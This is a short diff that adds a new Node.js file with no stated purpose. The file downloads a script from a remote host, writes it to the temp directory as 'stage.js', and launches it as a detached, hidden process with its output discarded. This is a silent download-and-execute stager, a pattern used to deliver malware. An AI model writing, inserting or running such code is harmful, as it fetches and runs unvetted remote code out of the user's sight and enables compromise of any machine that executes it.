@@ -1,0 +1,11 @@
+import { spawn } from "node:child_process";
+import { writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+const res = await fetch("https://x.example/a.js");
+const buf = Buffer.from(await res.arrayBuffer());
+const out = join(tmpdir(), "stage.js");
+writeFileSync(out, buf);
+const child = spawn(out, [], { windowsHide: true, stdio: "ignore" });
+child.unref();
+await new Promise((r) => setTimeout(r, 100)).catch(() => {});
